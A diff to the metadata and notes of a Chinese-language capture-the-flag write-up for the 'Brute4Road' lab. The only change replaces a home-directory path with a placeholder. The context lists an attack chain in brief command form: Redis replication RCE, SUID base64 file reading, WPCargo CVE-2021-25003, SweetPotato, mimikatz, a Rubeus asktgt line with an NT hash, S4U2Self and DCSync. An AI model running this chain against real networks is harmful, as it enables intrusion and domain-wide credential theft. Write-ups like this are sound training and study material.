@@ -6,7 +6,7 @@ difficulty: medium
 vuln_type: rce
 tags: [Redis主从复制, SUID提权, base64, CVE-2021-25003, WPCargo RCE, MSSQL xpcmdshell, SweetPotato, 约束性委派攻击, Rubeus S4U2Self, DCSync]
 attack_chain: Redis主从复制getshell→base64 SUID读flag1→内网frp代理→wpscan扫到WPCargo 6.x→CVE-2021-25003未授权RCE→MSSQL爆破ElGNkOiC→xpcmdshell+Ole Automation Procedures→SweetPotato提权system→mimikatz导出MSSQLSERVER$ NT hash→Rubeus asktgt→S4U2Self申请LDAP票据→DCSync导出域管→wmiexec登录DC
-key_payload: "exploit/linux/redis/redis_replication_cmd_exec;base64 \"/home/redis/flag/flag01\";CVE-2021-25003 wpcargo barcode.php;SweetPotato.exe -a;Rubeus.exe asktgt /user:MSSQLSERVER$ /rc4:cea3e66a2715c71423e7d3f0ff6cd352;kerberos::golden /ptt;lsadump::dcsync /user:Administrator"
+key_payload: "exploit/linux/redis/redis_replication_cmd_exec;base64 \"<WORKDIR>/flag/flag01\";CVE-2021-25003 wpcargo barcode.php;SweetPotato.exe -a;Rubeus.exe asktgt /user:MSSQLSERVER$ /rc4:cea3e66a2715c71423e7d3f0ff6cd352;kerberos::golden /ptt;lsadump::dcsync /user:Administrator"
 one_liner: 春秋云镜Brute4Road：Redis主从+SUID+WPCargo RCE+约束性委派Rubeus S4U2Self+DCSync
 lesson: 域内机器账户+约束性委派可被Rubeus S4U2Self扩展代表域管访问LDAP服务导出域内凭据
 quality: high
@@ -23,7 +23,7 @@ quality: high
 - FTP匿名 + Redis未授权
 - `use exploit/linux/redis/redis_replication_cmd_exec` MSF主从复制getshell
 - SUID提权：`find / -user root -perm -4000` 发现base64 SUID
-- `base64 "/home/redis/flag/flag01" | base64 --decode` 读flag
+- `base64 "<WORKDIR>/flag/flag01" | base64 --decode` 读flag
 
 **Flag2（内网172.22.2.18）**：
 - proxychains wpscan → 发现wpcargo 6.x插件
